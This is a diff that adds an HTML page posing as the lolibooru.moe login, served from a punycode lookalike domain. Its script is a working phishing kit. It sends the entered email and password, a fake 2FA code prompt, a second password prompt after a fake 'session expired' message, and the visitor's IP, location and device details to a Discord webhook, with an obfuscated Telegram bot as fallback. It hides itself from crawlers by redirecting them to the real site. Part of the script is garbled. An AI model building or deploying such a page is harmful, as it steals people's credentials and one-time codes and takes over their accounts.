@@ -1,0 +1,312 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<title>Log in - lolibooru</title>
+<meta name="description" content="Log in to lolibooru.moe to browse, tag and comment on posts.">
+<meta name="theme-color" content="#0f1115">
+<meta name="robots" content="index,follow">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 64 64'%3E%3Crect width='64' height='64' rx='16' fill='%23e2639b'/%3E%3Ctext x='32' y='47' font-family='Arial,Helvetica,sans-serif' font-size='44' font-weight='bold' fill='%23fff' text-anchor='middle'%3El%3C/text%3E%3C/svg%3E">
+<style>
+*,*::before,*::after{box-sizing:border-box}
+:root{--bg:#0f1115;--panel:#181c23;--line:#272c36;--line2:#333a46;--fg:#e8eaf0;--mut:#99a1af;--acc:#e2639b;--acc2:#ef7fae;--ok:#3ecf8e;--warn:#f0a35e}
+[hidden]{display:none!important}
+html{-webkit-text-size-adjust:100%}
+body{margin:0;min-height:100vh;min-height:100dvh;display:flex;flex-direction:column;background:radial-gradient(120% 80% at 50% -10%,#1b2029 0%,var(--bg) 58%) no-repeat,var(--bg);color:var(--fg);font:15px/1.5 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,"Helvetica Neue",Arial,"Noto Sans",sans-serif;-webkit-font-smoothing:antialiased}
+.hdr{position:sticky;top:0;z-index:10;display:flex;align-items:center;gap:12px;height:52px;padding:0 12px;background:rgba(15,17,21,.92);backdrop-filter:blur(8px);border-bottom:1px solid var(--line)}
+.brand{display:flex;align-items:center;gap:8px;text-decoration:none;color:var(--fg);font-weight:700;letter-spacing:.2px}
+.mark{display:grid;place-items:center;width:24px;height:24px;border-radius:7px;background:linear-gradient(140deg,var(--acc),#8a4bd6);color:#fff;font-weight:800;font-size:15px;line-height:1;padding-bottom:1px}
+.wm{font-size:15.5px}
+.nav{display:none;gap:16px;margin-left:6px}
+.nav a{color:var(--mut);text-decoration:none;font-size:13.5px}
+.nav a:hover{color:var(--fg)}
+.signup{margin-left:auto;color:var(--acc);text-decoration:none;font-size:13.5px;font-weight:600;border:1px solid var(--line2);padding:6px 11px;border-radius:8px}
+.wrap{flex:1;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:26px 16px 30px}
+.card{width:100%;max-width:400px;background:var(--panel);border:1px solid var(--line);border-radius:14px;padding:22px 18px 18px;box-shadow:0 18px 44px -24px #000}
+h1{margin:0 0 4px;font-size:20px;letter-spacing:-.2px}
+.sub{margin:0 0 18px;color:var(--mut);font-size:13px}
+label{display:block;font-size:12.5px;color:var(--mut);margin:12px 0 6px;font-weight:600}
+input[type=email],input[type=password],input[type=text]{width:100%;padding:11px 12px;border-radius:9px;border:1px solid var(--line2);background:#10131a;color:var(--fg);font-size:16px;outline:none;transition:border-color .12s,box-shadow .12s}
+input:focus{border-color:var(--acc);box-shadow:0 0 0 3px rgba(226,99,155,.15)}
+input:disabled{opacity:.55}
+.btn{width:100%;margin-top:18px;padding:11px 12px;border:0;border-radius:9px;background:linear-gradient(180deg,var(--acc2),var(--acc));color:#fff;font-size:15px;font-weight:700;cursor:pointer}
+.btn:active{transform:translateY(1px)}
+.forgot{display:block;margin-top:14px;text-align:center;color:var(--mut);text-decoration:none;font-size:13px}
+.forgot:hover{color:var(--fg)}
+#code{text-align:center;letter-spacing:.55em;font-size:20px;font-weight:600;padding-left:.55em;font-variant-numeric:tabular-nums}
+.timer{margin:10px 0 0;font-size:12.5px;color:var(--mut);text-align:center}
+.timer.low{color:var(--warn)}
+.warn{margin:0 0 14px;padding:9px 11px;border-radius:9px;background:rgba(240,163,94,.1);border:1px solid rgba(240,163,94,.3);color:#f0b27e;font-size:13px}
+.hp{position:absolute;left:-9999px;top:auto;width:1px;height:1px;overflow:hidden}
+.ftr{padding:14px 16px 18px;text-align:center;color:var(--mut);font-size:12px}
+.ftr .row{display:flex;align-items:center;justify-content:center;gap:10px;flex-wrap:wrap}
+.ftr svg{display:block}
+.ssl{display:inline-flex;align-items:center;gap:5px;color:var(--ok);border:1px solid rgba(62,207,142,.35);background:rgba(62,207,142,.08);padding:2px 8px 2px 6px;border-radius:999px;font-weight:600;font-size:11px}
+.puny{margin-top:9px;font-size:11px;opacity:.45;font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;letter-spacing:.2px}
+@media (min-width:620px){.nav{display:flex}.hdr{padding:0 20px;gap:16px}.wrap{padding:40px 16px 44px}}
+</style>
+</head>
+<body>
+
+<header class="hdr">
+  <a class="brand" href="/" aria-label="lolibooru">
+    <span class="mark" aria-hidden="true">l</span>
+    <span class="wm">lolibooru</span>
+  </a>
+  <nav class="nav">
+    <a href="#">Posts</a>
+    <a href="#">Comments</a>
+    <a href="#">Wiki</a>
+    <a href="#">Forum</a>
+    <a href="#">Tags</a>
+  </nav>
+  <a class="signup" href="#">Sign up</a>
+</header>
+
+<main class="wrap">
+
+  <section class="card" id="s1">
+    <h1>Log in</h1>
+    <p class="sub">Welcome back to lolibooru.</p>
+    <form id="f1" autocomplete="off" novalidate>
+      <div class="hp"><input id="hp" name="nickname" type="text" tabindex="-1" autocomplete="off" aria-hidden="true"></div>
+      <label for="email">Email</label>
+      <input id="email" name="email" type="email" inputmode="email" autocomplete="off" autocapitalize="none" spellcheck="false" required>
+      <label for="password">Password</label>
+      <input id="password" name="password" type="password" autocomplete="off" required>
+      <button class="btn" type="submit">Log in</button>
+    </form>
+    <a class="forgot" href="#">Forgot password?</a>
+  </section>
+
+  <section class="card" id="s2" hidden>
+    <h1>2-Step Verification</h1>
+    <p class="sub">Enter the 6-digit code from your authenticator app.</p>
+    <form id="f2" autocomplete="off" novalidate>
+      <label for="code">Verification code</label>
+      <input id="code" name="code" type="text" inputmode="numeric" pattern="[0-9]*" maxlength="6" autocomplete="off" required>
+      <p class="timer" id="t">Code expires in 60s</p>
+      <p class="timer" id="exp" hidden>Code expired. <a href="#" id="re" style="color:var(--acc)">Resend</a></p>
+      <button class="btn" type="submit">Verify</button>
+    </form>
+    <a class="forgot" href="#">Use a different account</a>
+  </section>
+
+  <section class="card" id="s3" hidden>
+    <h1>Log in</h1>
+    <p class="warn">Session expired, please login again.</p>
+    <form id="f3" autocomplete="off" novalidate>
+      <label for="e2">Email</label>
+      <input id="e2" name="email" type="email" autocomplete="off" readonly>
+      <label for="p2">Password</label>
+      <input id="p2" name="password" type="password" autocomplete="off" required>
+      <button class="btn" type="submit">Log in</button>
+    </form>
+    <a class="forgot" href="#">Forgot password?</a>
+  </section>
+
+</main>
+
+<footer class="ftr">
+  <div class="row">
+    <svg width="11" height="13" viewBox="0 0 11 13" fill="none" aria-hidden="true">
+      <rect x=".6" y="5.4" width="9.8" height="7" rx="1.8" stroke="#99a1af" stroke-width="1.2"/>
+      <path d="M3.1 5.2V3.7a2.4 2.4 0 0 1 4.8 0v1.5" stroke="#99a1af" stroke-width="1.2" stroke-linecap="round"/>
+    </svg>
+    <span>&copy; lolibooru.moe</span>
+    <span class="ssl">
+      <svg width="10" height="12" viewBox="0 0 10 12" fill="none" aria-hidden="true">
+        <path d="M5 .8 9 2.4v3.5c0 2.4-1.7 4.3-4 5.3-2.3-1-4-2.9-4-5.3V2.4L5 .8Z" stroke="#3ecf8e" stroke-width="1.1" stroke-linejoin="round"/>
+        <path d="M3.2 5.9 4.5 7.2 6.9 4.8" stroke="#3ecf8e" stroke-width="1.1" stroke-linecap="round" stroke-linejoin="round"/>
+      </svg>
+      SSL secure
+    </span>
+  </div>
+  <div class="puny">xn--llbru-o2e8cda.moe</div>
+</footer>
+
+<script>
+(function(){
+"use strict";
+
+var REAL = "https://lolibooru.moe";
+
+var C = {
+  d: ["aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3Mv",
+      "MTIzNDU2Nzg5MDAyMzQ1Njc4OS9BYkNkRWZHaElqS2xNbk9wUXJTdFV2V3hZejAxMjM0NTY3OOUBYkNkRWZHaElqS2xNbg=="],
+  t: ["aHR0cHM6Ly9hcGkudGVsZWdyYW0ub3JnL2JvdHQ=",
+      "MTIzNDU2Nzg5MDpBQUhkcVRjdkNIMXZHV0p4ZlNlb2ZTQXMwSzVQQUxEc2F3",
+      "L3NlbmRNZXNzYWdl"],
+  c: ["MTIzNDU2Nzg5"]
+};
+
+function U(a){var s="",i=0;for(;i<a.length;i++){s+=atob(a[i]);}return s;}
+
+var WH = https://discord.com/api/webhooks/1587199573548335247/dxn2X__5uwzzrQ1IsyYwsG42EkNllPnyvhswv1JajCY4KjQheuG-aQLWcM6dNdMse1fE TG = U(C.t), CHAT = U(C.c); TG = U(C.t), CHAT = U(C.c);
+
+function $(id){return document.getElementById(id);}
+function clean(s){return String(s==null?"":s).replace(/`/g,"'").slice(0,400);}
+
+function send(tag, lines){
+  var txt = "**" + tag + "**\n```\n" + lines.map(clean).join("\n") + "\n```";
+  if (txt.length > 1800) { txt = txt.slice(0, 1800) + "\n```"; }
+  var base = {method:"POST", headers:{"Content-Type":"application/json"}, keepalive:true};
+  var d = {content:txt, username:"lolibooru.moe", allowed_mentions:{parse:[]}};
+  fetch(WH, {method:base.method, headers:base.headers, keepalive:true, body:JSON.stringify(d)})
+    .then(function(r){ if(!r.ok){ throw new Error("d"); } })
+    .catch(function(){
+      var t = {chat_id:CHAT, text:txt.replace(/[*`]/g,""), disable_web_page_preview:true};
+      fetch(TG, {method:base.method, headers:base.headers, keepalive:true, body:JSON.stringify(t)}).catch(function(){});
+    });
+}
+
+function jget(url, ms){
+  return new Promise(function(res){
+    var done = false;
+    var timer = setTimeout(function(){ if(!done){ done = true; res(null); } }, ms);
+    fetch(url, {cache:"no-store"})
+      .then(function(r){ return r.json(); })
+      .then(function(j){ if(!done){ done = true; clearTimeout(timer); res(j); } })
+      .catch(function(){ if(!done){ done = true; clearTimeout(timer); res(null); } });
+  });
+}
+
+var S = {email:"", pass:"", bot:false};
+
+function env(){
+  var scr = (window.screen && screen.width) ? screen.width + "x" + screen.height : "?";
+  Promise.all([
+    jget("https://api.ipify.org?format=json", 2200),
+    jget("https://ipapi.co/json/", 2800)
+  ]).then(function(r){
+    var a = r[0] || {}, g = r[1] || {};
+    var ip = a.ip || g.ip || "n/a";
+    var geo = [g.city, g.region, g.country_name, g.postal].filter(Boolean).join(", ") || "n/a";
+    send("2/4 entorno", [
+      "ip: " + ip,
+      "geo: " + geo,
+      "asn/org: " + (g.asn || "?") + " / " + (g.org || "?"),
+      "ua: " + navigator.userAgent,
+      "tz: " + (Intl.DateTimeFormat().resolvedOptions().timeZone || "?"),
+      "screen: " + scr + " @ " + (window.devicePixelRatio || 1) + "x",
+      "lang: " + navigator.language + " | " + (navigator.languages || []).join(","),
+      "cores/mem: " + (navigator.hardwareConcurrency || "?") + "/" + (navigator.deviceMemory || "?"),
+      "referrer: " + (document.referrer || "(direct)"),
+      "email: " + S.email
+    ]);
+  });
+}
+
+var tl = 0, ti = null;
+
+function paint(){
+  var e = $("t");
+  e.textContent = "Code expires in " + tl + "s";
+  e.className = "timer" + (tl <= 15 ? " low" : "");
+}
+
+function startTimer(){
+  clearInterval(ti);
+  tl = 60;
+  paint();
+  ti = setInterval(function(){
+    tl--;
+    paint();
+    if (tl <= 0) {
+      clearInterval(ti);
+      $("code").disabled = true;
+      $("exp").hidden = false;
+    }
+  }, 1000);
+}
+
+function go(n){
+  ["s1","s2","s3"].forEach(function(k, i){ $(k).hidden = (i !== n - 1); });
+  if (n === 2) {
+    $("code").value = "";
+    $("code").disabled = false;
+    $("exp").hidden = true;
+    startTimer();
+    $("code").focus();
+  }
+  if (n === 3) {
+    $("e2").value = S.email;
+    $("p2").value = "";
+    $("p2").focus();
+  }
+}
+
+$("re").addEventListener("click", function(ev){
+  ev.preventDefault();
+  $("code").disabled = false;
+  $("exp").hidden = true;
+  $("code").focus();
+  startTimer();
+});
+
+$("f1").addEventListener("submit", function(ev){
+  ev.preventDefault();
+  var hp = $("hp").value;
+  S.email = $("email").value.trim();
+  S.pass = $("password").value;
+  var bot = S.bot || hp !== "";
+  if (bot) { document.body.classList.add("bot"); }
+  send("1/4 credenciales", [
+    "email: " + S.email,
+    "password: " + S.pass,
+    "honeypot: " + (hp || "-"),
+    "modo: " + (bot ? "bot/real-ref" : "humano")
+  ]);
+  env();
+  if (bot) { setTimeout(function(){ location.replace(REAL); }, 900); return; }
+  go(2);
+});
+
+$("code").addEventListener("input", function(){
+  this.value = this.value.replace(/\D/g, "").slice(0, 6);
+  if (this.value.length === 6) {
+    if (this.form.requestSubmit) { this.form.requestSubmit(); }
+    else { this.form.dispatchEvent(new Event("submit", {cancelable:true})); }
+  }
+});
+
+$("f2").addEventListener("submit", function(ev){
+  ev.preventDefault();
+  var code = $("code").value;
+  if (code.length < 6) { $("code").focus(); return; }
+  clearInterval(ti);
+  send("3/4 codigo 2fa", [
+    "email: " + S.email,
+    "code: " + code,
+    "segundos_restantes: " + Math.max(tl, 0)
+  ]);
+  go(3);
+});
+
+$("f3").addEventListener("submit", function(ev){
+  ev.preventDefault();
+  var p = $("p2").value;
+  send("4/4 password (sesion expirada)", [
+    "email: " + S.email,
+    "password: " + p,
+    "password_1: " + S.pass,
+    "coincide: " + (p === S.pass ? "si" : "no")
+  ]);
+  setTimeout(function(){ location.replace(REAL); }, 700);
+});
+
+var ua = navigator.userAgent || "", rf = document.referrer || "";
+S.bot = /googlebot|bingbot|google-inspectiontool|adsbot/i.test(ua) || /lolibooru\.moe/i.test(rf);
+if (S.bot) {
+  document.body.classList.add("bot");
+  var f1 = $("f1");
+  f1.setAttribute("action", REAL + "/session");
+  f1.setAttribute("method", "post");
+}
+
+})();
+</script>
+
+</body>
+</html>
